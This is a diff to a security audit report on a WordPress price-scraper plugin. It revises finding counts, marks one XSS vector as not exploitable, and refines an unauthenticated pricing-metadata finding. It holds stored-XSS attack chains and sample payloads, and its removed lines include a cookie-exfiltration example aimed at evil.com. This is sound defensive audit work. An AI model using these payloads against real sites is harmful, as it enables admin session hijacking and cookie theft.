@@ -2,7 +2,7 @@
 
 **Date:** 2026-12-27
 **Branch:** `chore/technical-audit-roadmap`
-**HEAD:** `ed0fee53`
+**HEAD:** `2303bf7`
 **Scope:** Static security audit of all 17 PHP source files in the Ani Torob Scraper plugin.
 **Method:** Source-code reading only. No log file contents inspected. No live-site testing.
 
@@ -10,19 +10,19 @@
 
 ## 1. Executive Summary
 
-The plugin has **14 security findings** ranging from Critical to Informational. The most severe is an **unauthenticated POST handler** in `dashboard-page.php` that executes on every request (including frontend) and allows modification of product and variation metadata — including pricing and currency-mode fields — with no authentication, nonce, or capability check.
+The plugin has **14 security findings** ranging from Critical to Informational. The most severe is an **unauthenticated modification of product pricing and currency metadata** via a top-level POST handler in `dashboard-page.php` that executes on every request (including frontend) with no authentication, nonce, or capability check.
 
 | Severity | Count |
 |----------|-------|
-| Critical | 2 |
-| High | 2 |
-| Medium | 5 |
-| Low | 3 |
+| Critical | 1 |
+| High | 3 |
+| Medium | 4 |
+| Low | 4 |
 | Informational | 2 |
 
 **Key themes:**
 
-- **Unauthenticated meta modification:** A top-level POST handler in `dashboard-page.php` is reachable on any POST request without any access control.
+- **Unauthenticated pricing metadata modification:** A top-level POST handler in `dashboard-page.php` is reachable on any POST request without any access control and modifies a fixed set of nine pricing and currency metadata keys.
 - **Missing authorization:** 7 of 15 AJAX handlers lack `current_user_can()` checks; 1 lacks both nonce and capability.
 - **Output escaping gaps:** Log data is injected into a JavaScript context and rendered as raw HTML in the "load more" path. Crawler service fields are rendered without `esc_attr()`.
 - **CSRF exposure:** The main products form and one AJAX handler lack nonce verification.
@@ -211,10 +211,12 @@ $price = torob_scraper_get_price($torob_url);
 | 2 | `includes/min-prices.php` | 42 | `get_col()` | `SELECT ID FROM {$wpdb->posts} WHERE post_type IN ('product', 'product_variation') AND post_status = 'publish'` | No |
 | 3 | `includes/min-prices.php` | 102 | `get_results()` | `SELECT p.ID, pm1.meta_value, pm2.meta_value, pm3.meta_value FROM {$wpdb->posts} p LEFT JOIN {$wpdb->postmeta} pm1...pm3... WHERE p.post_type IN ('product','product_variation')` | No |
 | 4 | `includes/min-prices.php` | 157 | `get_results()` | `SELECT p.ID, pm1.meta_value, pm2.meta_value FROM {$wpdb->posts} p LEFT JOIN {$wpdb->postmeta} pm1...pm2... WHERE p.post_type IN ('product','product_variation')` | No |
+| 5 | `admin/dashboard-general-tab.php` | 36 | `get_results()` | `SELECT ID, post_title FROM {$wpdb->posts} WHERE post_type = 'mnswmc' AND post_status = 'publish'` | No |
+| 6 | `admin/dashboard-general-tab.php` | 44 | `get_col()` | `SELECT DISTINCT meta_value FROM {$wpdb->postmeta} WHERE meta_key = '_mnswmc_dependence_type' AND meta_value <> ''` | No |
 
-**Total: 4 raw `$wpdb` queries.** All use static SQL with only `{$wpdb->table}` interpolation. No user-supplied values are interpolated into any query.
+**Total: 6 raw `$wpdb` queries.** All use static SQL with only `{$wpdb->table}` interpolation. No user-supplied values are interpolated into any query.
 
-> **Note:** `includes/min-prices.php` line 10 uses `get_option('mnswmc_currency_rates')` (WordPress Options API), not a raw `$wpdb` query. `admin/dashboard-general-tab.php` uses `get_posts()` (WordPress API), not raw `$wpdb`.
+> **Note:** `includes/min-prices.php` line 10 uses `get_option('mnswmc_currency_rates')` (WordPress Options API), not a raw `$wpdb` query. `admin/dashboard-general-tab.php` line 4 uses `get_posts()` (WordPress API) for the scrap lists, but also contains two raw `$wpdb` queries (lines 36 and 44) for currency and dependence-type lookups.
 
 ### 5.2 Assessment
 
@@ -286,15 +288,9 @@ All price and ID inputs are properly coerced:
 
 **File:** `admin/dashboard-logs-tab.php` lines 100–128
 
-The "load more logs" feature has **two distinct XSS vectors**:
+The "load more logs" feature has **one confirmed XSS vector**:
 
-**Vector A — JS Context (Line 103):**
-```javascript
-const allLogs = <?php echo json_encode(array_values($recent_logs)); ?>;
-```
-`json_encode()` without `JSON_HEX_TAG` flag can produce `</script>` breakout if log data contains that sequence.
-
-**Vector B — DOM XSS via innerHTML (Lines 113–121):**
+**Vector — DOM XSS via innerHTML (Lines 113–121):**
 ```javascript
 const html = `<tr>
     <td>${parts[0]}</td>
@@ -306,15 +302,22 @@ const html = `<tr>
 </tr>`;
 $tbody.append(html);
 ```
-Log fields are interpolated into an HTML template string and inserted via jQuery `.append()` (innerHTML). Any HTML in log data executes.
+Log fields are interpolated into an HTML template string and inserted via jQuery `.append()` (innerHTML). `parts[2]` (the URL field) is in an `href` attribute position — a double quote breaks out of the attribute. `parts[0]`, `parts[1]`, `parts[3]`, `parts[4]` are in text-content positions and would render any HTML they contain.
 
-**Attack chain (combined with SEC-001 or SEC-014):**
-1. Attacker injects a crafted string into the log file:
-   - Via SEC-001: Any authenticated user calls `torob_test_scraper_ajax` with `test_url = <img src=x onerror=alert(document.cookie)>`
-   - Via SEC-014: Unauthenticated POST to any URL with `torob_link[123]=<payload>` (the URL is logged when the scraper processes it)
-2. `torob_scraper_get_price()` logs the raw string to `torob-scraper-log.txt` (scraper.php line 104)
-3. Admin opens Logs tab, clicks "Load More" (triggers JS path for logs 51+)
-4. Malicious HTML injected into DOM → JavaScript executes in admin's session
+**Not demonstrated — Script context breakout (Line 103):**
+```javascript
+const allLogs = <?php echo json_encode(array_values($recent_logs)); ?>;
+```
+PHP's `json_encode()` escapes forward slashes by default (unless `JSON_UNESCAPED_SLASHES` is set). A literal `</script>` in log data becomes `<\/script>` in the JSON output, which the HTML parser does not recognize as a script-terminating sequence. This vector is **not exploitable** under the current encoding behavior.
+
+**Attack chain (via SEC-001 — direct path):**
+1. Attacker (any authenticated user) calls `torob_test_scraper_ajax` with `test_url` containing a crafted string (e.g., `x" onmouseover="alert(document.cookie)`).
+2. `torob_scraper_get_price()` logs the raw string to `torob-scraper-log.txt` (scraper.php line 104).
+3. Admin opens Logs tab, clicks "Load More" (triggers JS path for logs 51+).
+4. Malicious HTML injected into DOM → JavaScript executes in admin's session.
+
+**Indirect path (via SEC-014 — requires prerequisite):**
+The SEC-014 POST handler stores the URL via `esc_url_raw()` into `_torob_scraper_link` meta. It does **not** write to the log file. For the URL to reach the log, a subsequent scraper execution (manual check, cron job, or bulk operation) must process that product. This is a multi-step chain with an additional prerequisite.
 
 **Note:** The initial 50 logs (server-rendered, lines 80–87) ARE properly escaped. The vulnerability is specifically in the "load more" JavaScript path.
 
@@ -443,7 +446,7 @@ The `torob_scraper_debug_mode` option is checked with three different values acr
 | ID | Severity | Confidence | Title | Location |
 |----|----------|------------|-------|----------|
 | SEC-001 | **High** | VERIFIED | Missing nonce and capability check on `torob_test_scraper_ajax` | `admin/ajax-handler.php:531–545` |
-| SEC-002 | **High** | VERIFIED | Stored XSS via "Load More" JS — script context breakout + HTML attribute injection | `admin/dashboard-logs-tab.php:100–128` |
+| SEC-002 | **High** | VERIFIED | Stored XSS via "Load More" JS — HTML attribute/DOM injection | `admin/dashboard-logs-tab.php:100–128` |
 | SEC-003 | **High** | VERIFIED | 6 AJAX handlers missing `current_user_can()` | `admin/ajax-handler.php:548,595,675,768,783,798` |
 | SEC-004 | **Medium** | VERIFIED | CSRF: `torob_scraper_delete_cron_job` has capability but no nonce | `admin/ajax-handler.php:724–735` |
 | SEC-005 | **Medium** | VERIFIED | CSRF: Dashboard products form has no nonce | `admin/dashboard-page.php:1–120` |
@@ -451,11 +454,11 @@ The `torob_scraper_debug_mode` option is checked with three different values acr
 | SEC-007 | **Medium** | VERIFIED | Crawler service name/URL rendered without `esc_attr()` | `admin/dashboard-crawler-tab.php:44–45` |
 | SEC-008 | **Low** | VERIFIED/UNVERIFIED | REST API `torob_url` — no `wp_http_validate_url()` (proxy-side unverified) | `includes/rest-api.php:14` |
 | SEC-009 | **Low** | VERIFIED | `$_POST` accessed without `wp_unslash()` in 5 files | Multiple |
-| SEC-010 | **Low** | VERIFIED | Raw `$wpdb` without `prepare()` (4 queries, static SQL) | `min-prices.php`, `ajax-handler.php` |
+| SEC-010 | **Low** | VERIFIED | Raw `$wpdb` without `prepare()` (6 queries, static SQL) | `min-prices.php`, `ajax-handler.php`, `dashboard-general-tab.php` |
 | SEC-011 | **Low** | VERIFIED | Minor output escaping gaps | Multiple |
 | SEC-012 | **Informational** | VERIFIED | No `wp_http_validate_url()` on proxy service URLs | `admin/dashboard-crawler-tab.php:22` |
 | SEC-013 | **Informational** | VERIFIED | `admin_notices` hook in `ajax-handler.php` — DB query on every admin page | `admin/ajax-handler.php:4–27` |
-| SEC-014 | **Critical** | VERIFIED | Unauthenticated POST handler — arbitrary product meta modification | `admin/dashboard-page.php:5–215` |
+| SEC-014 | **Critical** | VERIFIED | Unauthenticated modification of product pricing and currency metadata | `admin/dashboard-page.php:5–215` |
 
 ---
 
@@ -521,7 +524,7 @@ add_action('wp_ajax_torob_test_scraper_ajax', function () {
 });
 ```
 
-### SEC-014: Unauthenticated POST Handler — Arbitrary Product Meta Modification
+### SEC-014: Unauthenticated Modification of Product Pricing and Currency Metadata
 
 | Field | Value |
 |-------|-------|
@@ -546,7 +549,7 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_POST['torob_link'])) {
 
 There is **no** `is_admin()` check, **no** `is_user_logged_in()` check, **no** `current_user_can()` check, **no** `check_admin_referer()` / `wp_verify_nonce()`, and **no** other access control anywhere in the execution path.
 
-**Affected metadata keys (all modifiable by unauthenticated attacker):**
+**Affected metadata keys (fixed set of nine, all modifiable by unauthenticated attacker):**
 
 | Meta Key | Line(s) | Impact |
 |----------|---------|--------|
@@ -602,15 +605,9 @@ Or better: move the handler into a proper `admin_post_` hook or AJAX handler wit
 | **Location** | `admin/dashboard-logs-tab.php` lines 100–128 |
 | **CWE** | CWE-79 (XSS) |
 
-**Evidence:** Two distinct injection vectors exist in the "load more" JavaScript:
+**Evidence:** One confirmed injection vector exists in the "load more" JavaScript:
 
-**Vector A — Script Context Breakout (line 103):**
-```php
-const allLogs = <?php echo json_encode(array_values($recent_logs)); ?>;
-```
-`json_encode()` without `JSON_HEX_TAG` does not escape `<` or `>`. If any log entry contains the literal string `</script>`, the JSON output breaks out of the `<script>` block, allowing arbitrary JavaScript/HTML injection into the admin page.
-
-**Vector B — HTML Attribute/DOM Injection (lines 113–121):**
+**Vector — HTML Attribute/DOM Injection (lines 113–121):**
 ```javascript
 const html = `
     <tr>
@@ -625,23 +622,29 @@ $tbody.append(html);
 ```
 `parts[2]` (the URL field) is interpolated into an `href` attribute without escaping. A URL containing `"` breaks out of the attribute. `parts[0]`, `parts[1]`, `parts[3]`, `parts[4]` are in text-content positions and would render any HTML they contain.
 
-**Illustrative payloads (not executed):**
-- Vector A: A log entry containing `</script><script>document.location='https://evil.com/?c='+document.cookie</script>`
-- Vector B: A URL field containing `x" onmouseover="alert(document.cookie)` → produces `<a href="x" onmouseover="alert(document.cookie)" target="_blank">`
+**Not demonstrated — Script context breakout (line 103):**
+`json_encode()` without `JSON_HEX_TAG` was initially assessed as a potential `</script>` breakout vector. However, PHP's `json_encode()` escapes forward slashes by default, producing `<\/script>` instead of `</script>`. The HTML parser does not recognize `<\/script>` as a script-terminating sequence. This vector is **not exploitable** under the current encoding behavior.
 
-**Scenario:**
-1. Attacker injects a crafted string into the log file (via SEC-001 or SEC-014).
-2. An admin navigates to the Logs tab and clicks "Load More" (or the page loads with >50 entries).
-3. The JavaScript renders the malicious log entry, executing the injected code in the admin's browser session.
+**Illustrative payload (not executed):**
+- A URL field containing `x" onmouseover="alert(document.cookie)` → produces `<a href="x" onmouseover="alert(document.cookie)" target="_blank">`
+
+**Scenario (direct path via SEC-001):**
+1. Attacker (any authenticated user) calls `torob_test_scraper_ajax` with a crafted `test_url`.
+2. `torob_scraper_get_price()` logs the raw string to `torob-scraper-log.txt` (scraper.php line 104).
+3. An admin navigates to the Logs tab and clicks "Load More" (or the page loads with >50 entries).
+4. The JavaScript renders the malicious log entry, executing the injected code in the admin's browser session.
+
+**Indirect path (via SEC-014 — requires prerequisite):**
+The SEC-014 POST handler stores the URL via `esc_url_raw()` into `_torob_scraper_link` meta. It does not write to the log file. For the URL to reach the log, a subsequent scraper execution (manual check, cron job, or bulk operation) must process that product.
 
 **Impact:** Full admin session compromise — cookie theft, session hijacking, arbitrary admin actions.
 
 **Recommendation:**
-1. Use `json_encode($data, JSON_HEX_TAG | JSON_HEX_APOS | JSON_HEX_QUOT | JSON_HEX_AMP)`.
-2. Replace innerHTML template with DOM API (`document.createElement()`, `.textContent`).
-3. Or render all logs server-side with `esc_html()`/`esc_url()`.
+1. Replace innerHTML template with DOM API (`document.createElement()`, `.textContent`).
+2. Or render all logs server-side with `esc_html()`/`esc_url()`.
+3. As defense-in-depth, use `json_encode($data, JSON_HEX_TAG | JSON_HEX_APOS | JSON_HEX_QUOT | JSON_HEX_AMP)`.
 
-**Dependencies:** SEC-001 or SEC-014 (input vector to get malicious data into the log file)
+**Dependencies:** SEC-001 (direct input vector to get malicious data into the log file)
 
 ### SEC-003: Missing Capability Checks on 6 AJAX Handlers
 
@@ -749,7 +752,7 @@ $tbody.append(html);
 | ID | Summary | Recommendation |
 |----|---------|----------------|
 | SEC-009 | `wp_unslash()` missing before `$_POST` access (5 files) | Add `wp_unslash()` at handler entry |
-| SEC-010 | Raw `$wpdb` without `prepare()` (4 queries, static SQL, no injection) | Use `prepare()` for consistency |
+| SEC-010 | Raw `$wpdb` without `prepare()` (6 queries, static SQL, no injection) | Use `prepare()` for consistency |
 | SEC-011 | Minor `esc_attr()`/`esc_url()` gaps in table rendering | Add escaping to dynamic attributes |
 | SEC-012 | No `wp_http_validate_url()` on proxy service URLs | Add validation on save |
 | SEC-013 | `admin_notices` hook in `admin/ajax-handler.php` lines 4–27 executes a DB query on every admin page load | Scope to dashboard page or cache the result |
@@ -776,7 +779,7 @@ $tbody.append(html);
 | **Medium** (data tampering / info disclosure) | SEC-006 | SEC-004, SEC-005, SEC-007 | — |
 | **Low** (code quality) | SEC-008–013 | — | — |
 
-**Overall risk rating: CRITICAL** — driven by SEC-014 (unauthenticated product meta modification) which requires no authentication and can directly impact store pricing and revenue. The SEC-001 → SEC-002 chain (stored XSS) is the second-highest priority.
+**Overall risk rating: CRITICAL** — driven by SEC-014 (unauthenticated modification of product pricing and currency metadata) which requires no authentication and can directly impact store pricing and revenue. The SEC-001 → SEC-002 chain (stored XSS) is the second-highest priority.
 
 ---
 
@@ -812,9 +815,9 @@ $tbody.append(html);
 
 ## 17. Conclusion
 
-The plugin has a **critical unauthenticated vulnerability** (SEC-014) in `dashboard-page.php` where a top-level POST handler executes on every request without any access control, allowing unauthenticated modification of product and variation metadata including pricing fields. This is the highest-priority remediation item.
+The plugin has a **critical unauthenticated vulnerability** (SEC-014) in `dashboard-page.php` where a top-level POST handler executes on every request without any access control, allowing unauthenticated modification of a fixed set of nine product pricing and currency metadata keys. This is the highest-priority remediation item.
 
-The second-highest priority is the SEC-001 → SEC-002 chain: the `torob_test_scraper_ajax` handler (missing nonce and capability) enables log injection, which the unescaped "load more" JavaScript in the logs tab renders as executable code — a viable stored XSS attack against administrators.
+The second-highest priority is the SEC-001 → SEC-002 chain: the `torob_test_scraper_ajax` handler (missing nonce and capability) enables direct log injection, which the unescaped "load more" JavaScript in the logs tab renders as executable code — a viable stored XSS attack against administrators.
 
 The remaining findings are defense-in-depth gaps (missing capability checks, missing nonces, missing output escaping) that individually have lower exploitability but collectively weaken the security posture.
 
